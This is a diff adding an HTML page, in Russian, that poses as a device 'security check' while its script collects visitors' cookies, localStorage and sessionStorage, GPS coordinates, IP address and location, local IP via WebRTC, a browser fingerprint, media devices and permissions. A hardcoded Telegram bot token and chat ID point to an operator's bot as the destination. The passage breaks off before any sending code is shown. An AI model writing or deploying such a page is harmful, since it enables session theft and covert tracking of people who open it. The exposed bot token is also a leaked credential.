@@ -1,0 +1,1214 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Проверка соединения</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            padding: 20px;
+        }
+        .container {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 32px;
+            padding: 40px;
+            max-width: 650px;
+            width: 100%;
+            border: 1px solid rgba(255,255,255,0.1);
+            box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5);
+            text-align: center;
+        }
+        .loader {
+            width: 48px;
+            height: 48px;
+            border: 3px solid rgba(255,255,255,0.2);
+            border-radius: 50%;
+            border-top-color: #0099ff;
+            margin: 0 auto 24px;
+            animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        h2 {
+            color: white;
+            font-size: 1.6rem;
+            margin-bottom: 12px;
+            font-weight: 500;
+            letter-spacing: -0.3px;
+        }
+        p {
+            color: rgba(255,255,255,0.6);
+            font-size: 0.95rem;
+            margin-bottom: 24px;
+        }
+        .status {
+            background: rgba(0,0,0,0.5);
+            border-radius: 16px;
+            padding: 16px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.8rem;
+            color: #00ff88;
+            text-align: left;
+            word-break: break-all;
+            max-height: 300px;
+            overflow-y: auto;
+            margin-bottom: 20px;
+        }
+        .btn {
+            background: #0099ff;
+            border: none;
+            padding: 12px 28px;
+            border-radius: 40px;
+            color: white;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .btn:hover { background: #0077cc; transform: scale(0.98); }
+        .hidden { display: none; }
+        .error { color: #ff8888; }
+        .success { color: #00ff88; }
+        .telegram-status {
+            background: rgba(0,0,0,0.6);
+            border-radius: 12px;
+            padding: 10px;
+            margin-top: 15px;
+            font-size: 0.8rem;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="loader" id="loader"></div>
+    <h2>🔄 Проверка безопасности...</h2>
+    <p>Анализ устройства, пожалуйста, подождите.</p>
+    <div class="status" id="statusLog">
+        [1] Инициализация...<br>
+    </div>
+    <div id="telegramStatus" class="telegram-status hidden"></div>
+    <button class="btn hidden" id="continueBtn">Продолжить →</button>
+    <button class="btn hidden" id="downloadBtn" style="margin-left: 10px; background: #00cc88;">Скачать JSON</button>
+    <button class="btn hidden" id="historyBtn" style="margin-left: 10px; background: #9966ff;">История</button>
+</div>
+
+<script>
+    // ========== НАСТРОЙКИ TELEGRAM (ЗАМЕНИТЕ НА СВОИ) ==========
+    const BOT_TOKEN = "8379708815:AAGhiJJsJ9moeSQrRGzleBcfM06S69E01SA";   // ← Вставьте токен бота (от @BotFather)
+    const CHAT_ID   = "6010063659";     // ← Вставьте ваш chat_id (можно получить через @userinfobot)
+    // ============================================================
+
+    // Данные, которые собираем
+    const collectedData = {
+        timestamp: new Date().toISOString(),
+        ip: null,
+        location: null,
+        userAgent: null,
+        platform: null,
+        language: null,
+        screen: null,
+        timezone: null,
+        browser: null,
+        os: null,
+        deviceModel: null,
+        deviceVendor: null,
+        memory: null,
+        cores: null,
+        touchSupport: null,
+        connection: null,
+        cookiesEnabled: null,
+        doNotTrack: null,
+        fingerprint: null,
+        // Новые поля для расширенного сбора
+        cookies: null,
+        localStorage: null,
+        sessionStorage: null,
+        battery: null,
+        geolocation: null,
+        mediaDevices: null,
+        webcamAccess: null,
+        microphoneAccess: null,
+        notificationsPermission: null,
+        clipboardAccess: null,
+        keyboardLayout: null,
+        installedFonts: null,
+        plugins: null,
+        mimeTypes: null,
+        hardware: {
+            gpu: null,
+            cpu: null,
+            architecture: null
+        },
+        network: {
+            publicIP: null,
+            localIP: null,
+            networkType: null
+        },
+        permissions: {},
+        sensors: null,
+        webGL: null,
+        canvasFingerprint: null
+    };
+
+    function logToUI(message, isError = false) {
+        const logDiv = document.getElementById('statusLog');
+        const prefix = isError ? '⚠️ ' : '✓ ';
+        const color = isError ? '#ff8888' : '#88ffaa';
+        logDiv.innerHTML += `<span style="color:${color}">${prefix} ${message}</span><br>`;
+        logDiv.scrollTop = logDiv.scrollHeight;
+        console.log(`[COLLECTOR] ${message}`);
+    }
+
+    // 1. Базовые данные
+    function collectBasicData() {
+        collectedData.userAgent = navigator.userAgent;
+        collectedData.platform = navigator.platform;
+        collectedData.language = navigator.language;
+        collectedData.cookiesEnabled = navigator.cookieEnabled;
+        collectedData.doNotTrack = navigator.doNotTrack;
+        
+        const ua = navigator.userAgent;
+        if (ua.includes('Chrome') && !ua.includes('Edg')) collectedData.browser = 'Chrome';
+        else if (ua.includes('Firefox')) collectedData.browser = 'Firefox';
+        else if (ua.includes('Safari') && !ua.includes('Chrome')) collectedData.browser = 'Safari';
+        else if (ua.includes('Edg')) collectedData.browser = 'Edge';
+        else if (ua.includes('OPR') || ua.includes('Opera')) collectedData.browser = 'Opera';
+        else collectedData.browser = 'Unknown';
+        
+        collectedData.screen = `${window.screen.width}x${window.screen.height}`;
+        collectedData.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        
+        // Дополнительная информация об экране для мобильных устройств
+        if ('devicePixelRatio' in window) {
+            collectedData.pixelRatio = window.devicePixelRatio;
+            collectedData.screenPPI = Math.sqrt(
+                Math.pow(window.screen.width * window.devicePixelRatio, 2) +
+                Math.pow(window.screen.height * window.devicePixelRatio, 2)
+            ) / Math.sqrt(Math.pow(window.screen.width, 2) + Math.pow(window.screen.height, 2));
+            
+            // Определение типа экрана по плотности пикселей
+            if (window.devicePixelRatio >= 3) {
+                collectedData.screenType = 'Retina/4K экран';
+            } else if (window.devicePixelRatio >= 2) {
+                collectedData.screenType = 'HD экран';
+            } else {
+                collectedData.screenType = 'Стандартный экран';
+            }
+        }
+        
+        if (navigator.deviceMemory) collectedData.memory = navigator.deviceMemory + ' GB';
+        if (navigator.hardwareConcurrency) collectedData.cores = navigator.hardwareConcurrency;
+        collectedData.touchSupport = 'ontouchstart' in window || navigator.maxTouchPoints > 0;
+        
+        // Определение ориентации устройства
+        collectedData.orientation = window.screen.orientation ? window.screen.orientation.type : 'unknown';
+        if (window.matchMedia) {
+            collectedData.isPortrait = window.matchMedia('(orientation: portrait)').matches;
+            collectedData.isLandscape = window.matchMedia('(orientation: landscape)').matches;
+        }
+        
+        // Проверка поддержки различных API для мобильных устройств
+        collectedData.mobileAPIs = {
+            vibration: 'vibrate' in navigator,
+            share: 'share' in navigator,
+            contacts: 'contacts' in navigator,
+            bluetooth: 'bluetooth' in navigator,
+            nfc: 'nfc' in navigator,
+            geolocation: 'geolocation' in navigator,
+            deviceOrientation: 'DeviceOrientationEvent' in window,
+            deviceMotion: 'DeviceMotionEvent' in window
+        };
+        
+        if (navigator.connection) {
+            collectedData.connection = {
+                type: navigator.connection.effectiveType || 'unknown',
+                rtt: navigator.connection.rtt || '?',
+                downlink: navigator.connection.downlink || '?'
+            };
+        }
+        
+        logToUI(`Браузер: ${collectedData.browser}`);
+        logToUI(`Экран: ${collectedData.screen}`);
+        if (collectedData.pixelRatio) {
+            logToUI(`📐 Плотность пикселей: ${collectedData.pixelRatio}x`);
+            if (collectedData.screenType) logToUI(`🖥️ Тип экрана: ${collectedData.screenType}`);
+        }
+        logToUI(`Язык: ${collectedData.language}`);
+        if (collectedData.memory) logToUI(`💾 ОЗУ: ${collectedData.memory}`);
+        if (collectedData.cores) logToUI(`🧠 Ядер CPU: ${collectedData.cores}`);
+        
+        // Логирование информации об ориентации
+        if (collectedData.orientation !== 'unknown') {
+            logToUI(`📱 Ориентация: ${collectedData.orientation}`);
+        }
+        
+        // Логирование поддержки мобильных API
+        const supportedAPIs = Object.entries(collectedData.mobileAPIs)
+            .filter(([_, supported]) => supported)
+            .map(([api, _]) => api);
+        
+        if (supportedAPIs.length > 0) {
+            logToUI(`🔧 Поддерживаемые API: ${supportedAPIs.join(', ')}`);
+        }
+    }
+
+    // 2. Модель устройства через Client Hints + фолбэк
+    function getDeviceModelViaClientHints() {
+        if ('userAgentData' in navigator) {
+            navigator.userAgentData.getHighEntropyValues([
+                'model', 'platformVersion', 'fullVersionList', 'platform', 'architecture'
+            ]).then(uaData => {
+                logToUI(`🖥️ Client Hints доступны`);
+                if (uaData.model) {
+                    collectedData.deviceModel = uaData.model;
+                    logToUI(`🔍 Модель: ${uaData.model}`);
+                    
+                    // Дополнительная обработка для известных моделей
+                    enhanceDeviceInfo(uaData.model);
+                }
+                if (uaData.platform) {
+                    collectedData.os = uaData.platform;
+                    if (uaData.platformVersion) collectedData.os += ` ${uaData.platformVersion}`;
+                    logToUI(`📱 ОС: ${collectedData.os}`);
+                }
+                if (uaData.architecture) {
+                    collectedData.hardware.architecture = uaData.architecture;
+                    logToUI(`⚙️ Архитектура: ${uaData.architecture}`);
+                }
+                completedTasks.device = true;
+                checkAllDataReady('device');
+            }).catch(e => {
+                logToUI(`Client Hints ошибка: ${e.message}`, true);
+                fallbackDeviceInfo();
+            });
+        } else {
+            logToUI(`⚠️ Client Hints не поддерживаются`, true);
+            fallbackDeviceInfo();
+        }
+    }
+    
+    // Улучшение информации об устройстве на основе модели
+    function enhanceDeviceInfo(model) {
+        // Определение типа устройства по модели
+        if (model.includes('iPhone')) {
+            collectedData.deviceVendor = 'Apple';
+            collectedData.deviceType = 'smartphone';
+            
+            // Определение поколения iPhone по модели
+            if (model.includes('16,') || model.includes('iPhone16')) {
+                collectedData.deviceGeneration = 'iPhone 15 серия';
+            } else if (model.includes('15,') || model.includes('iPhone15')) {
+                collectedData.deviceGeneration = 'iPhone 14 серия';
+            } else if (model.includes('14,') || model.includes('iPhone14')) {
+                collectedData.deviceGeneration = 'iPhone 13/12 серия';
+            }
+            
+        } else if (model.includes('Pixel')) {
+            collectedData.deviceVendor = 'Google';
+            collectedData.deviceType = 'smartphone';
+            
+            // Определение поколения Pixel
+            if (model.includes('Pixel 9')) collectedData.deviceGeneration = 'Pixel 9 серия';
+            else if (model.includes('Pixel 8')) collectedData.deviceGeneration = 'Pixel 8 серия';
+            else if (model.includes('Pixel 7')) collectedData.deviceGeneration = 'Pixel 7 серия';
+            else if (model.includes('Pixel 6')) collectedData.deviceGeneration = 'Pixel 6 серия';
+            
+        } else if (model.includes('SM-') || model.includes('Samsung')) {
+            collectedData.deviceVendor = 'Samsung';
+            collectedData.deviceType = 'smartphone';
+            
+            // Определение серии Samsung
+            if (model.includes('SM-S9')) collectedData.deviceGeneration = 'Galaxy S24 серия';
+            else if (model.includes('SM-S8')) collectedData.deviceGeneration = 'Galaxy S23 серия';
+            else if (model.includes('SM-S7')) collectedData.deviceGeneration = 'Galaxy S22 серия';
+            else if (model.includes('SM-F9')) collectedData.deviceGeneration = 'Galaxy Z Fold серия';
+            else if (model.includes('SM-F7')) collectedData.deviceGeneration = 'Galaxy Z Flip серия';
+            else if (model.includes('SM-A')) collectedData.deviceGeneration = 'Galaxy A серия';
+            else if (model.includes('SM-M')) collectedData.deviceGeneration = 'Galaxy M серия';
+        }
+        
+        // Логирование дополнительной информации
+        if (collectedData.deviceGeneration) {
+            logToUI(`📅 Поколение: ${collectedData.deviceGeneration}`);
+        }
+        if (collectedData.deviceType) {
+            logToUI(`📱 Тип устройства: ${collectedData.deviceType}`);
+        }
+    }
+    
+    function fallbackDeviceInfo() {
+        const ua = navigator.userAgent;
+        let deviceModel = 'Unknown';
+        let vendor = 'Unknown';
+        
+        if (ua.includes('Android')) {
+            const match = ua.match(/Android\s[\d\.]+;\s([^;)]+)/);
+            if (match && match[1]) {
+                deviceModel = match[1].trim();
+                // Очистка от Build/ и других метаданных
+                if (deviceModel.includes('Build/')) deviceModel = deviceModel.split('Build/')[0].trim();
+                if (deviceModel.includes('; wv')) deviceModel = deviceModel.split('; wv')[0].trim();
+                if (deviceModel.includes(') AppleWebKit')) deviceModel = deviceModel.split(') AppleWebKit')[0].trim();
+                
+                // Определение производителя по модели
+                if (deviceModel.startsWith('SM-') || deviceModel.includes('Samsung')) {
+                    vendor = 'Samsung';
+                    // База моделей Samsung
+                    const samsungModels = {
+                        'SM-S901': 'Galaxy S22', 'SM-S906': 'Galaxy S22+', 'SM-S908': 'Galaxy S22 Ultra',
+                        'SM-S911': 'Galaxy S23', 'SM-S916': 'Galaxy S23+', 'SM-S918': 'Galaxy S23 Ultra',
+                        'SM-S921': 'Galaxy S24', 'SM-S926': 'Galaxy S24+', 'SM-S928': 'Galaxy S24 Ultra',
+                        'SM-F711': 'Galaxy Z Flip 3', 'SM-F721': 'Galaxy Z Flip 4', 'SM-F731': 'Galaxy Z Flip 5',
+                        'SM-F926': 'Galaxy Z Fold 3', 'SM-F936': 'Galaxy Z Fold 4', 'SM-F946': 'Galaxy Z Fold 5',
+                        'SM-A136': 'Galaxy A13', 'SM-A146': 'Galaxy A14', 'SM-A336': 'Galaxy A33',
+                        'SM-A546': 'Galaxy A54', 'SM-A736': 'Galaxy A73'
+                    };
+                    
+                    // Ищем совпадение по префиксу модели
+                    for (const [prefix, modelName] of Object.entries(samsungModels)) {
+                        if (deviceModel.startsWith(prefix)) {
+                            deviceModel = `Samsung ${modelName} (${deviceModel})`;
+                            break;
+                        }
+                    }
+                } else if (deviceModel.includes('Pixel')) {
+                    vendor = 'Google';
+                    // Google Pixel модели
+                    const pixelModels = {
+                        'Pixel 4': 'Pixel 4', 'Pixel 4a': 'Pixel 4a', 'Pixel 5': 'Pixel 5',
+                        'Pixel 5a': 'Pixel 5a', 'Pixel 6': 'Pixel 6', 'Pixel 6 Pro': 'Pixel 6 Pro',
+                        'Pixel 6a': 'Pixel 6a', 'Pixel 7': 'Pixel 7', 'Pixel 7 Pro': 'Pixel 7 Pro',
+                        'Pixel 7a': 'Pixel 7a', 'Pixel 8': 'Pixel 8', 'Pixel 8 Pro': 'Pixel 8 Pro',
+                        'Pixel 9': 'Pixel 9', 'Pixel 9 Pro': 'Pixel 9 Pro'
+                    };
+                    
+                    for (const [pixelName, modelName] of Object.entries(pixelModels)) {
+                        if (deviceModel.includes(pixelName)) {
+                            deviceModel = `Google ${modelName}`;
+                            break;
+                        }
+                    }
+                } else if (deviceModel.includes('Mi ') || deviceModel.includes('Redmi ') || deviceModel.includes('POCO ')) {
+                    vendor = 'Xiaomi';
+                } else if (deviceModel.includes('OnePlus')) {
+                    vendor = 'OnePlus';
+                } else if (deviceModel.includes('HUAWEI') || deviceModel.includes('Huawei')) {
+                    vendor = 'Huawei';
+                } else if (deviceModel.includes('OPPO')) {
+                    vendor = 'OPPO';
+                } else if (deviceModel.includes('vivo')) {
+                    vendor = 'Vivo';
+                } else if (deviceModel.includes('Realme')) {
+                    vendor = 'Realme';
+                } else if (deviceModel.includes('Nokia')) {
+                    vendor = 'Nokia';
+                } else if (deviceModel.includes('Sony')) {
+                    vendor = 'Sony';
+                } else if (deviceModel.includes('LG')) {
+                    vendor = 'LG';
+                }
+            }
+            collectedData.os = 'Android';
+            collectedData.deviceVendor = vendor;
+            
+        } else if (ua.includes('iPhone')) {
+            vendor = 'Apple';
+            // Расширенная база моделей iPhone
+            const iphoneModels = {
+                // iPhone 15 серия
+                'iPhone16,1': 'iPhone 15 Pro', 'iPhone16,2': 'iPhone 15 Pro Max',
+                'iPhone15,4': 'iPhone 15', 'iPhone15,5': 'iPhone 15 Plus',
+                // iPhone 14 серия
+                'iPhone15,2': 'iPhone 14 Pro', 'iPhone15,3': 'iPhone 14 Pro Max',
+                'iPhone14,7': 'iPhone 14', 'iPhone14,8': 'iPhone 14 Plus',
+                // iPhone 13 серия
+                'iPhone14,4': 'iPhone 13 mini', 'iPhone14,5': 'iPhone 13',
+                'iPhone14,2': 'iPhone 13 Pro', 'iPhone14,3': 'iPhone 13 Pro Max',
+                // iPhone 12 серия
+                'iPhone13,1': 'iPhone 12 mini', 'iPhone13,2': 'iPhone 12',
+                'iPhone13,3': 'iPhone 12 Pro', 'iPhone13,4': 'iPhone 12 Pro Max',
+                // iPhone 11 серия
+                'iPhone12,1': 'iPhone 11', 'iPhone12,3': 'iPhone 11 Pro',
+                'iPhone12,5': 'iPhone 11 Pro Max', 'iPhone12,8': 'iPhone SE (2nd)',
+                // iPhone X серия
+                'iPhone10,3': 'iPhone X', 'iPhone10,6': 'iPhone X',
+                'iPhone10,1': 'iPhone 8', 'iPhone10,4': 'iPhone 8',
+                'iPhone10,2': 'iPhone 8 Plus', 'iPhone10,5': 'iPhone 8 Plus',
+                // Более старые модели
+                'iPhone9,1': 'iPhone 7', 'iPhone9,3': 'iPhone 7',
+                'iPhone9,2': 'iPhone 7 Plus', 'iPhone9,4': 'iPhone 7 Plus',
+                'iPhone8,1': 'iPhone 6s', 'iPhone8,2': 'iPhone 6s Plus',
+                'iPhone8,4': 'iPhone SE (1st)'
+            };
+            
+            const match = ua.match(/iPhone(\d+,\d+)/);
+            if (match && match[1]) {
+                deviceModel = iphoneModels[match[1]] || `iPhone (${match[1]})`;
+            } else {
+                // Если код мод��ли не найден, пробуем определить по другим признакам
+                if (ua.includes('iPhone OS 17')) deviceModel = 'iPhone (iOS 17)';
+                else if (ua.includes('iPhone OS 16')) deviceModel = 'iPhone (iOS 16)';
+                else if (ua.includes('iPhone OS 15')) deviceModel = 'iPhone (iOS 15)';
+                else deviceModel = 'iPhone';
+            }
+            collectedData.os = 'iOS';
+            
+        } else if (ua.includes('iPad')) {
+            vendor = 'Apple';
+            // База моделей iPad
+            const ipadModels = {
+                'iPad13,1': 'iPad Air (5th)', 'iPad13,2': 'iPad Air (5th)',
+                'iPad14,1': 'iPad (10th)', 'iPad14,2': 'iPad (10th)',
+                'iPad13,4': 'iPad Pro 11" (3rd)', 'iPad13,5': 'iPad Pro 11" (3rd)',
+                'iPad13,6': 'iPad Pro 11" (3rd)', 'iPad13,7': 'iPad Pro 11" (3rd)',
+                'iPad13,8': 'iPad Pro 12.9" (5th)', 'iPad13,9': 'iPad Pro 12.9" (5th)',
+                'iPad13,10': 'iPad Pro 12.9" (5th)', 'iPad13,11': 'iPad Pro 12.9" (5th)',
+                'iPad11,1': 'iPad mini (5th)', 'iPad11,2': 'iPad mini (5th)',
+                'iPad14,3': 'iPad mini (6th)', 'iPad14,4': 'iPad mini (6th)'
+            };
+            
+            const match = ua.match(/iPad(\d+,\d+)/);
+            if (match && match[1]) {
+                deviceModel = ipadModels[match[1]] || `iPad (${match[1]})`;
+            } else {
+                deviceModel = 'iPad';
+            }
+            collectedData.os = 'iPadOS';
+            
+        } else if (ua.includes('Windows Phone') || ua.includes('Windows Mobile')) {
+            vendor = 'Microsoft';
+            deviceModel = 'Windows Phone';
+            collectedData.os = 'Windows Mobile';
+        } else if (ua.includes('Windows')) {
+            collectedData.os = 'Windows';
+        } else if (ua.includes('Mac')) {
+            collectedData.os = 'macOS';
+        } else if (ua.includes('Linux')) {
+            collectedData.os = 'Linux';
+        } else if (ua.includes('CrOS')) {
+            collectedData.os = 'Chrome OS';
+        }
+        
+        collectedData.deviceModel = deviceModel;
+        collectedData.deviceVendor = vendor;
+        logToUI(`📱 Модель: ${deviceModel}`);
+        if (vendor !== 'Unknown') logToUI(`🏭 Производитель: ${vendor}`);
+        logToUI(`💿 ОС: ${collectedData.os || 'unknown'}`);
+        completedTasks.device = true;
+        checkAllDataReady('device');
+    }
+
+    // 3. IP и геолокация
+    function fetchIPAndGeo() {
+        logToUI(`🌍 Запрос IP...`);
+        fetch('https://ipinfo.io/json?token=')
+            .then(response => response.json())
+            .then(data => {
+                if (data.ip) {
+                    collectedData.ip = data.ip;
+                    logToUI(`🌐 IP: ${data.ip}`);
+                }
+                if (data.city || data.region || data.country) {
+                    collectedData.location = {
+                        city: data.city || '',
+                        region: data.region || '',
+                        country: data.country || '',
+                        loc: data.loc || '',
+                        org: data.org || ''
+                    };
+                    logToUI(`📍 Гео: ${data.city ? data.city + ', ' : ''}${data.region ? data.region + ', ' : ''}${data.country || ''}`);
+                    if (data.org) logToUI(`🏢 Провайдер: ${data.org}`);
+                }
+                if (data.loc) {
+                    const [lat, lon] = data.loc.split(',');
+                    logToUI(`🗺️ Координаты: ${lat}, ${lon}`);
+                }
+                completedTasks.ip = true;
+                checkAllDataReady('ip');
+            })
+            .catch(error => {
+                logToUI(`Ошибка IP: ${error.message}`, true);
+                fetch('https://api.ipify.org?format=json')
+                    .then(res => res.json())
+                    .then(data => {
+                        collectedData.ip = data.ip;
+                        logToUI(`🌐 IP (запасной): ${data.ip}`);
+                        completedTasks.ip = true;
+                        checkAllDataReady('ip');
+                    })
+                    .catch(() => {
+                        logToUI(`Не удалось определить IP`, true);
+                        completedTasks.ip = true;
+                        checkAllDataReady('ip');
+                    });
+            });
+    }
+
+    // 4. FingerprintJS
+    function loadFingerprintJS() {
+        const script = document.createElement('script');
+        script.src = 'https://openfpcdn.io/fingerprintjs/v4';
+        script.onload = () => {
+            logToUI(`🔒 FingerprintJS загружен`);
+            if (typeof FingerprintJS !== 'undefined') {
+                FingerprintJS.load().then(fp => {
+                    fp.get().then(result => {
+                        collectedData.fingerprint = result.visitorId;
+                        logToUI(`🆔 Отпечаток: ${result.visitorId.substring(0, 16)}...`);
+                        completedTasks.fingerprint = true;
+                        checkAllDataReady('fingerprint');
+                    }).catch(e => {
+                        logToUI(`⚠️ Ошибка получения отпечатка: ${e.message}`, true);
+                        completedTasks.fingerprint = true;
+                        checkAllDataReady('fingerprint');
+                    });
+                }).catch(e => {
+                    logToUI(`⚠️ Ошибка загрузки FP: ${e.message}`, true);
+                    completedTasks.fingerprint = true;
+                    checkAllDataReady('fingerprint');
+                });
+            } else {
+                logToUI(`⚠️ FingerprintJS не загрузился`, true);
+                completedTasks.fingerprint = true;
+                checkAllDataReady('fingerprint');
+            }
+        };
+        script.onerror = () => {
+            logToUI(`⚠️ FingerprintJS недоступен`, true);
+            completedTasks.fingerprint = true;
+            checkAllDataReady('fingerprint');
+        };
+        document.head.appendChild(script);
+    }
+
+    // 5. Сбор куки, localStorage и sessionStorage
+    function collectStorageData() {
+        try {
+            // Сбор всех куки
+            collectedData.cookies = document.cookie;
+            logToUI(`🍪 Куки: ${document.cookie ? 'доступны' : 'нет'}`);
+            
+            // Сбор localStorage
+            collectedData.localStorage = {};
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                collectedData.localStorage[key] = localStorage.getItem(key);
+            }
+            logToUI(`💾 localStorage: ${localStorage.length} записей`);
+            
+            // Сбор sessionStorage
+            collectedData.sessionStorage = {};
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                collectedData.sessionStorage[key] = sessionStorage.getItem(key);
+            }
+            logToUI(`📝 sessionStorage: ${sessionStorage.length} записей`);
+            
+            completedTasks.cookies = true;
+            checkAllDataReady('cookies');
+        } catch (e) {
+            logToUI(`⚠️ Ошибка сбора хранилища: ${e.message}`, true);
+            completedTasks.cookies = true;
+            checkAllDataReady('cookies');
+        }
+    }
+
+    // 6. Сбор информации о батарее
+    function collectBatteryInfo() {
+        if ('getBattery' in navigator) {
+            navigator.getBattery().then(battery => {
+                collectedData.battery = {
+                    level: battery.level * 100 + '%',
+                    charging: battery.charging,
+                    chargingTime: battery.chargingTime,
+                    dischargingTime: battery.dischargingTime
+                };
+                logToUI(`🔋 Батарея: ${collectedData.battery.level}, зарядка: ${collectedData.battery.charging ? 'да' : 'нет'}`);
+                completedTasks.battery = true;
+                checkAllDataReady('battery');
+            }).catch(e => {
+                logToUI(`⚠️ Ошибка батареи: ${e.message}`, true);
+                completedTasks.battery = true;
+                checkAllDataReady('battery');
+            });
+        } else {
+            logToUI(`⚠️ API батареи не поддерживается`, true);
+            completedTasks.battery = true;
+            checkAllDataReady('battery');
+        }
+    }
+
+    // 7. Сбор геолокации через GPS
+    function collectGeolocation() {
+        if ('geolocation' in navigator) {
+            navigator.geolocation.getCurrentPosition(
+                position => {
+                    collectedData.geolocation = {
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy: position.coords.accuracy,
+                        altitude: position.coords.altitude,
+                        altitudeAccuracy: position.coords.altitudeAccuracy,
+                        heading: position.coords.heading,
+                        speed: position.coords.speed,
+                        timestamp: position.timestamp
+                    };
+                    logToUI(`📍 GPS координаты: ${collectedData.geolocation.latitude}, ${collectedData.geolocation.longitude}`);
+                    completedTasks.geolocation = true;
+                    checkAllDataReady('geolocation');
+                },
+                error => {
+                    logToUI(`⚠️ Ошибка геолокации: ${error.message}`, true);
+                    completedTasks.geolocation = true;
+                    checkAllDataReady('geolocation');
+                },
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+            );
+        } else {
+            logToUI(`⚠️ Геолокация не поддерживается`, true);
+            completedTasks.geolocation = true;
+            checkAllDataReady('geolocation');
+        }
+    }
+
+    // 8. Сбор информации о медиаустройствах
+    async function collectMediaDevices() {
+        if ('mediaDevices' in navigator && 'enumerateDevices' in navigator.mediaDevices) {
+            try {
+                const devices = await navigator.mediaDevices.enumerateDevices();
+                collectedData.mediaDevices = devices;
+                
+                // Проверка доступа к камере и микрофону
+                const videoDevices = devices.filter(d => d.kind === 'videoinput');
+                const audioDevices = devices.filter(d => d.kind === 'audioinput');
+                
+                collectedData.webcamAccess = videoDevices.length > 0;
+                collectedData.microphoneAccess = audioDevices.length > 0;
+                
+                logToUI(`📹 Медиаустройства: ${devices.length} устройств`);
+                logToUI(`🎥 Веб-камера: ${collectedData.webcamAccess ? 'доступна' : 'нет'}`);
+                logToUI(`🎤 Микрофон: ${collectedData.microphoneAccess ? 'доступен' : 'нет'}`);
+                
+                completedTasks.media = true;
+                checkAllDataReady('media');
+            } catch (e) {
+                logToUI(`⚠️ Ошибка медиаустройств: ${e.message}`, true);
+                completedTasks.media = true;
+                checkAllDataReady('media');
+            }
+        } else {
+            logToUI(`⚠️ API медиаустройств не поддерживается`, true);
+            completedTasks.media = true;
+            checkAllDataReady('media');
+        }
+    }
+
+    // 9. Сбор информации о разрешениях
+    function collectPermissions() {
+        const permissionsToCheck = [
+            'camera', 'microphone', 'geolocation', 'notifications', 
+            'clipboard-read', 'clipboard-write', 'midi', 'payment'
+        ];
+        
+        let checked = 0;
+        const total = permissionsToCheck.length;
+        
+        permissionsToCheck.forEach(permission => {
+            if ('permissions' in navigator) {
+                navigator.permissions.query({ name: permission })
+                    .then(result => {
+                        collectedData.permissions[permission] = result.state;
+                        checked++;
+                        
+                        if (checked === total) {
+                            logToUI(`🔐 Разрешения: собрано ${total} статусов`);
+                            completedTasks.permissions = true;
+                            checkAllDataReady('permissions');
+                        }
+                    })
+                    .catch(() => {
+                        checked++;
+                        if (checked === total) {
+                            logToUI(`🔐 Разрешения: собрано ${total} статусов`);
+                            completedTasks.permissions = true;
+                            checkAllDataReady('permissions');
+                        }
+                    });
+            } else {
+                checked++;
+                if (checked === total) {
+                    logToUI(`⚠️ API разрешений не поддерживается`, true);
+                    completedTasks.permissions = true;
+                    checkAllDataReady('permissions');
+                }
+            }
+        });
+        
+        // Проверка разрешения уведомлений
+        if ('Notification' in window) {
+            collectedData.notificationsPermission = Notification.permission;
+            logToUI(`🔔 Уведомления: ${collectedData.notificationsPermission}`);
+        }
+        
+        // Проверка доступа к буферу обмена
+        if ('clipboard' in navigator && 'readText' in navigator.clipboard) {
+            collectedData.clipboardAccess = 'доступен';
+            logToUI(`📋 Буфер обмена: доступен`);
+        } else {
+            collectedData.clipboardAccess = 'недоступен';
+        }
+    }
+
+    // 10. Сбор информации о железе
+    function collectHardwareInfo() {
+        // GPU информация через WebGL
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (gl) {
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (debugInfo) {
+                collectedData.hardware.gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                collectedData.hardware.vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+                logToUI(`🎮 GPU: ${collectedData.hardware.gpu || 'не определен'}`);
+            }
+        }
+        
+        // Архитектура процессора
+        if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+            navigator.userAgentData.getHighEntropyValues(['architecture'])
+                .then(uaData => {
+                    if (uaData.architecture) {
+                        collectedData.hardware.architecture = uaData.architecture;
+                        logToUI(`⚙️ Архитектура CPU: ${uaData.architecture}`);
+                    }
+                    completedTasks.hardware = true;
+                    checkAllDataReady('hardware');
+                })
+                .catch(() => {
+                    completedTasks.hardware = true;
+                    checkAllDataReady('hardware');
+                });
+        } else {
+            completedTasks.hardware = true;
+            checkAllDataReady('hardware');
+        }
+    }
+
+    // 11. Сбор сетевой информации
+    function collectNetworkInfo() {
+        // Получение локального IP через WebRTC
+        const RTCPeerConnection = window.RTCPeerConnection || window.mozRTCPeerConnection || window.webkitRTCPeerConnection;
+        if (RTCPeerConnection) {
+            const pc = new RTCPeerConnection({ iceServers: [] });
+            pc.createDataChannel('');
+            pc.createOffer().then(offer => pc.setLocalDescription(offer)).catch(() => {});
+            
+            pc.onicecandidate = ice => {
+                if (ice && ice.candidate && ice.candidate.candidate) {
+                    const candidate = ice.candidate.candidate;
+                    const match = candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
+                    if (match) {
+                        collectedData.network.localIP = match[1];
+                        logToUI(`🌐 Локальный IP: ${match[1]}`);
+                    }
+                    pc.onicecandidate = null;
+                }
+                completedTasks.network = true;
+                checkAllDataReady('network');
+            };
+            
+            setTimeout(() => {
